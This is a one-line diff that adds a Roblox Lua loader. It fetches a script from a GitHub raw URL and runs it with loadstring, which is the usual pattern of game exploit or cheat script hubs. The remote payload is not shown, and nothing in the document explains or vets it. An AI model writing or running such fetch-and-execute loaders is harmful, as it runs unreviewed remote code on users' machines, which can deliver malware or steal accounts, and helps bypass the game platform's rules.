@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/ItsIYce/Iyce/refs/heads/main/main.lua"))()
